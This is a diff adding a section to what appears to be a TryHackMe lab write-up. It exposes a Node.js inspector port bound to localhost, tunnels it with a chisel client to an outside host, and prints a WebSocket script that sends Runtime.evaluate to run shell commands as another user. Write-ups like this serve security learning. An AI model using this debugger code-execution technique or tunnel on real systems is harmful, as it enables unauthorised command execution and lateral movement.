@@ -382,7 +382,99 @@ total 20
 4 drwxr-xr-x  4 ubuntu      ubuntu      4096 Jul 28 18:59 ubuntu
 ```
 
+And during process check got new info.
+![12](12.png)
+```sh
+pipelin+     599  0.0  2.2 856472 45032 ?        Ssl  08:12   0:00 /usr/bin/node --inspect=127.0.0.1:9229 processor.js
+```
+
+user pipeline running this process.
+## processor.js
+```sh
+'use strict';
+
+const os = require('os');
+
+let ticks = 0;
+
+function processBatch() {
+  ticks += 1;
+  const load = os.loadavg()[0].toFixed(2);
+  if (ticks % 12 === 0) {
+    console.log(`[telemetry] ${new Date().toISOString()} batches=${ticks} load=${load}`);
+  }
+}
+
+console.log('lotus-telemetry occupancy processor started');
+setInterval(processBatch, 5000);
+
+// Keep the event loop busy/alive indefinitely.
+process.stdin.resume();
+```
+
+## port 9229
+```sh
+poolside@tryhackme-2404:/$ curl http://127.0.0.1:9229/json
+curl http://127.0.0.1:9229/json
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   669  100   669    0     0   769k      0 --:--:-- --:--:-- --:--:--  653k
+[  {
+  "description": "node.js instance",
+  "devtoolsFrontendUrl": "devtools://devtools/bundled/js_app.html?experiments=true&v8only=true&ws=127.0.0.1:9229/d42e9772-2b2d-45f9-a221-2d834654f5bd",
+  "devtoolsFrontendUrlCompat": "devtools://devtools/bundled/inspector.html?experiments=true&v8only=true&ws=127.0.0.1:9229/d42e9772-2b2d-45f9-a221-2d834654f5bd",
+  "faviconUrl": "https://nodejs.org/static/images/favicons/favicon.ico",
+  "id": "d42e9772-2b2d-45f9-a221-2d834654f5bd",
+  "title": "processor.js",
+  "type": "node",
+  "url": "file:///opt/pipelinesvc/telemetry/processor.js",
+  "webSocketDebuggerUrl": "ws://127.0.0.1:9229/d42e9772-2b2d-45f9-a221-2d834654f5bd"
+} ]
+
+
+```
+
+The --inspect flag enables the Node.js Inspector (Chrome DevTools Protocol). This is a debugging interface that lets you inspect the running process.
+
+What does 127.0.0.1:9229 mean?
+- 127.0.0.1 = only listen on the local machine (localhost).
+- 9229 = the TCP port used by the inspector.
+
+So the debugger is available at:
+```sh
+127.0.0.1:9229
+
+or
+
+http://127.0.0.1:9229
+```
+
+And it can only be accessed on `127.0.0.1` for remote access need to port forward. This is the way to get 2nd user.
+So download chisel on machine,
+![13](13.png)
+
+And was able to create tunnel and got output.
+![14](14.png)
 
 
 
 
+chisel client 192.168.169.31:8081 R:9229:127.0.0.1:9229
+
+
+
+const WebSocket = require('ws');
+
+const ws = new WebSocket('ws://127.0.0.1:9229/d42e9772-2b2d-45f9-a221-2d834654f5bd');
+
+ws.on('open', () => {
+  ws.send(JSON.stringify({
+    id: 1,
+    method: 'Runtime.evaluate',
+    params: {
+      expression: "require('child_process').execSync('id').toString()"
+    }
+  }));
+});
+
+ws.on('message', (data) => console.log(data.toString()));
